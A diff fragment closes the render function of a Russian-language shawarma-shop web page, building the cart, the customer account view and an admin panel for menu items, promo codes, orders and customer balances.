+  }).join("")+'<div class="bar"><button onclick="clearCart()">'+(clearArmed?"Точно очистить?":"Очистить корзину")+'</button></div>':'<div class="empty">В этой корзине пусто. Выберите шаурму в меню.</div>';
+  $("cartTotal").textContent=items.length?(applied?"Скидка "+applied.pct+"% · ":"")+"Итого: "+totalNow()+" ₽":"";
+  var u=me();
+  $("authBox").hidden=!!u;$("meBox").hidden=!u;
+  if(u){
+    $("meName").textContent=u.name;$("meBal").textContent=u.balance+" ₽";
+    var fl=menu.filter(function(m){return favs.indexOf(m.id)>-1});
+    $("favList").innerHTML=fl.length?fl.map(function(m){return '<div class="line"><span>'+esc(m.name)+' — '+m.price+' ₽</span><button class="go" onclick="add('+m.id+')">В корзину</button></div>'}).join(""):'<div class="empty">Пока пусто. Нажмите на сердечко у любимой шаурмы.</div>';
+    var mo=orders.filter(function(o){return o.uid===u.id});
+    $("history").innerHTML=mo.length?mo.map(function(o){return '<div class="line"><span><span class="tag">'+esc(o.status)+'</span>'+esc(o.text)+' · к '+esc(o.time)+'</span><b>'+o.sum+' ₽</b></div>'}).join(""):'<div class="empty">Заказов пока нет. Оформите первый из корзины.</div>';
+  }
+  $("devLogin").hidden=devOk;$("devBody").hidden=!devOk;
+  if(devOk){
+    $("dBanner").value=settings.banner;$("dBrand").value=settings.brand;
+    $("promoList").innerHTML=promos.length?promos.map(function(p){return '<div class="line"><span><b>'+esc(p.code)+'</b> — скидка '+p.pct+'%</span><button onclick="delPromo(\''+esc(p.code)+'\')">Удалить</button></div>'}).join(""):'<div class="empty">Промокодов нет.</div>';
+    $("devList").innerHTML=menu.map(function(m){
+      return '<div class="edit" data-id="'+m.id+'"><input class="n" aria-label="Название" value="'+esc(m.name)+'"><input class="p" type="number" aria-label="Цена" value="'+m.price+'"><input class="d wide" aria-label="Описание" value="'+esc(m.desc)+'">'+(m.photo?'<img class="thumb wide" alt="" src="'+m.photo+'">':'')+'<input class="wide" type="file" accept="image/*" aria-label="Фото" onchange="setPhoto('+m.id+',this)">'+(m.photo?'<button class="wide" onclick="delPhoto('+m.id+')">Убрать фото</button>':'')+'<button class="wide" onclick="delItem('+m.id+')">Удалить позицию</button></div>'
+    }).join("");
+    $("devOrders").innerHTML=orders.length?orders.map(function(o){return '<div class="line"><span><span class="tag">'+esc(o.status)+'</span>'+esc(o.who)+': '+esc(o.text)+' · к '+esc(o.time)+(o.note?' · «'+esc(o.note)+'»':'')+'</span><span class="bar" style="margin:0"><b>'+o.sum+' ₽</b><button onclick="setStatus('+o.id+',\'Готово\')">Готово</button><button onclick="setStatus('+o.id+',\'Выдано\')">Выдано</button></span></div>'}).join(""):'<div class="empty">Заказов пока нет.</div>';
+    $("devUsers").innerHTML=users.length?users.map(function(x){return '<div class="line"><span>'+esc(x.name)+' · '+esc(x.login)+'</span><span class="bar" style="margin:0"><input id="bal'+x.id+'" type="number" style="width:110px" value="'+x.balance+'" aria-label="Баланс"><button class="go" onclick="setBalance('+x.id+')">Сохранить</button></span></div>'}).join(""):'<div class="empty">Клиентов пока нет.</div>';
+  }
+}
+var h=(location.hash||"").slice(1);
+show(["menu","cart","account","dev"].indexOf(h)>-1?h:"menu");
+</script>
+</body>
+</html>
